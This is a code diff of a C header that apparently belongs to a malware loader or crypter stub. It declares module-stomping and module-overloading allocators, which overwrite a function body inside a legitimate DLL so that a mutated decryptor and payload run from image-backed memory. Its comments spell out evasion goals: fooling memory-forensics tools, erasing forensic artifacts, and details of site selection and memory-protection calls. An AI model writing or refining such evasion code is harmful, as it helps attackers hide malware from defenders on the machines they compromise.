@@ -30,15 +30,18 @@ extern "C" {
 /*
  * Allocate memory via Module Stomping.
  * Loads the three DLLs identified by dll_indices (indices into g_DllPool) and
- * overrides the first executable section large enough for dwSize bytes.
+ * overwrites dwRequired bytes at the site chosen by FindStompSite(): the
+ * largest non-chained RUNTIME_FUNCTION in the host's .pdata that fits, i.e. a
+ * single function body — not a whole section.  Fallback: first executable
+ * section at offset 0.
  * Returns RW memory backed by a legitimate file on disk, or NULL on failure.
  *
- *  dwSize            — number of bytes needed
+ *  dwRequired        — number of bytes needed (mutated decryptor size)
  *  dll_indices       — 3-byte array of indices into g_DllPool (from .rsrc metadata)
- *  ppOriginalBytes   — [out] VirtualAlloc'd buffer holding the original .text bytes
+ *  ppOriginalBytes   — [out] VirtualAlloc'd buffer holding the original bytes
  *                      saved before stomping; the caller MUST restore and free this
  *                      after the payload is wiped.  NULL on failure to save.
- *  pOriginalBytesSz  — [out] size of ppOriginalBytes (== dwSize on success)
+ *  pOriginalBytesSz  — [out] size of ppOriginalBytes (== dwRequired on success)
  *
  * After the payload is done, the caller should:
  *   1. memcpy(*ppOriginalBytes, execBuf, *pOriginalBytesSz)  — write originals back
@@ -46,8 +49,13 @@ extern "C" {
  *   3. VirtualFree(*ppOriginalBytes, ...)                    — release save buffer
  * This prevents DEP violations when other DLLs call into the stomped region,
  * and removes the forensic artifact of a zeroed .text section in memory.
+ *
+ * NOTE: execBuf is function-aligned, NOT page-aligned.  NtProtectVirtualMemory
+ * rounds the base down and writes it back through the pointer, so every call
+ * must use a separate PVOID variable — never &execBuf, or the decryptor call
+ * target silently moves to the page base.
  */
-PVOID ModuleStomp_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
+PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
                         PVOID* ppOriginalBytes, SIZE_T* pOriginalBytesSz);
 
 /*
@@ -58,23 +66,26 @@ PVOID ModuleStomp_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
  * DLL file as the backing object (Type = MEM_IMAGE), which is indistinguishable
  * from a legitimately mapped image to memory forensics tools.
  *
- * The write target (.text section) is located and made PAGE_READWRITE via
- * NtProtect before returning, using the same copy-on-write mechanism as stomping.
+ * The write target is located by FindStompSite() (largest non-chained .pdata
+ * function that fits dwRequired) and made PAGE_READWRITE via NtProtect before
+ * returning, using the same copy-on-write mechanism as stomping.
  * Original bytes are saved identically so Stub.cpp can use the same restore path.
  *
- *  ppOriginalBytes   — [out] save buffer for the original .text bytes (VirtualAlloc'd)
- *  pOriginalBytesSz  — [out] size of save buffer (== dwSize on success)
+ *  dwRequired        — number of bytes needed (mutated decryptor size)
+ *  ppOriginalBytes   — [out] save buffer for the original bytes (VirtualAlloc'd)
+ *  pOriginalBytesSz  — [out] size of save buffer (== dwRequired on success)
  *  ppViewBase        — [out] base of the NtMapViewOfSection mapping; caller MUST call
  *                      NtUnmapViewOfSection(-1, *ppViewBase) after restore to discard
  *                      the private copy-on-write pages.
  *
  * Caller cleanup (in Stub.cpp):
  *   1. memcpy(*ppOriginalBytes → execBuf)  — write originals back
- *   2. NtProtect(execBuf, PAGE_EXECUTE_READ)
+ *   2. NtProtect(execBuf, PAGE_EXECUTE_READ)   ← via a separate PVOID, execBuf is
+ *                                                function-aligned, not page-aligned
  *   3. VirtualFree(*ppOriginalBytes)
  *   4. NtUnmapViewOfSection(-1, *ppViewBase)  ← removes COW private pages
  */
-PVOID ModuleOverload_Alloc(SIZE_T dwSize, const BYTE dll_indices[3],
+PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
                            PVOID* ppOriginalBytes, SIZE_T* pOriginalBytesSz,
                            PVOID* ppViewBase);
 
